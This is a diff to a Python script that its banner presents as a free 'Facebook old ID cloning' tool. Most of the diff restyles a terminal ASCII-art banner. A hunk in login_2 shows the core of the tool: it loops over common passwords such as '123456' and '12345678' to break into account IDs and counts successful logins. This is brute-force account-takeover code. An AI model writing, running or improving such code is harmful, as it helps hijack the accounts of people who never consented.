@@ -159,35 +159,44 @@ sys.stdout.write('\x1b]2;𓆩【N J R 】𓆪 \x07')
 
 
     # NJR Clover Logo - Green - Version 2.5
-def ____banner____():
+def _banner_():
+    import os, sys
     if 'win' in sys.platform:
         os.system('cls')
     else:
         os.system('clear')
-    
-    print("""\033[1;32m
-        
-███╗░░██╗  ░░░░░██╗  ██████╗░
-████╗░██║  ░░░░░██║  ██╔══██╗
-██╔██╗██║  ░░░░░██║  ██████╔╝
-██║╚████║  ██╗░░██║  ██╔══██╗
-██║░╚███║  ╚█████╔╝  ██║░░██║
-╚═╝░░╚══╝  ░╚════╝░  ╚═╝░░╚═╝
-                   
-☠️___________________________________________________☠️
+
+    print("""\033[1;37m
+███╗░░██╗  ░░░░░██╗  ██████╗░
+████╗░██║  ░░░░░██║  ██╔══██╗
+██╔██╗██║  ░░░░░██║  ██████╔╝
+\033[1;32m
+██║╚████║  ██╗░░██║  ██╔══██╗
+██║░╚███║  ╚█████╔╝  ██║░░██║
+╚═╝░░╚══╝  ░╚════╝░  ╚═╝░░╚═╝
 
 
-   {C}| ➝OWNER   {W}: NIDRAN AHMED⚔️
-   {C}| ➝GITHUB  {W}: mental-nidran-404 💀
-   {C}| ➝WORK    {W}: SYSTEM FUCKER 🔥
-   {C}| ➝VERSION {W}: 1.0 🤖
-   {C}| ➝TOOLS   {W}: FACEBOOK OLD ID CLONING ⚡
-   {C}| ➝STATUS  {W}: FREE TOOL  🖤                                                                                                      
- 
-   
-       🔥 LOGO KA KYA H UNKA TO KAAM HI JALNA 🔥
-☠️____________________________________________________☠️                 
 \033[0m""")
+
+print(f"""\033[1;36m
+_____________________________️
+\033[1;32m
+  | ➝OWNER : \033[1;37mNIDRAN AHMED⚔️
+  | ➝GITHUB : \033[1;37mmental-nidran-404 💀
+  | ➝WORK : \033[1;37mSYSTEM FUCKER 🔥
+  | ➝VERSION : \033[1;37m1.01🤖
+  | ➝TOOLS : \033[1;37mFACEBOOK OLD ID CLONING ⚡
+  | ➝STATUS : \033[1;37mFREE TOOL  🖤                                                                                                      
+\033[1;36m
+🔥 | ➝ \033[1;35mLOGO KA KYA H UNKA TO KAAM HI JALNA 🔥
+\033[1;36m
+️_______________________________
+\033[0m""")
+
+
+
+                   
+
 
 
 def creationyear(uid):
@@ -476,7 +485,7 @@ def login_2(uid):
     Login attempt method 2.
     """
     sys.stdout.write(f"\r\r\x1b[1;37m\x1b[38;5;196m+\x1b[1;37m\x1b[38;5;196m(\x1b[1;37mNJR-M2\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[38;5;192m{loop}\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[1;37mOK\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m(\x1b[38;5;192m{len(oks)}\x1b[38;5;196m)")
-    
+
     for pw in ('123456', '123123', '1234567', '12345678', '123456789'):
         try:
             with requests.Session() as session:
